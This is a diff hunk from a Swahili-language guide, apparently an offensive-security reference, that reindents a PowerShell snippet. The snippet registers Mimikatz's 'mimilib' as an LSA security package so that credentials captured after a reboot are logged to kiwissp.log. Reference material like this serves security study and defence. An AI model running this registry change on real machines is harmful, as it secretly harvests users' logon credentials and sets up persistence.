@@ -19,7 +19,7 @@ Thamani iliyopo kwa kawaida inaweza kuwa na vifurushi kama `kerberos`, `msv1_0`,
 Ongeza `mimilib` mwishoni bila kubadilisha vifurushi vilivyopo:
 ```powershell
 if ($packages -notcontains 'mimilib') {
-Set-ItemProperty -Path $lsaPath -Name 'Security Packages' -Value ($packages + 'mimilib')
+    Set-ItemProperty -Path $lsaPath -Name 'Security Packages' -Value ($packages + 'mimilib')
 }
 ```
 Baada ya kuwasha upya, package hupakiwa kwenye LSA, na credentials zinazokamatwa baadaye huandikwa kwenye `C:\Windows\System32\kiwissp.log` na implementation hii.<sup>[[2]](#references)[[3]](#references)</sup>
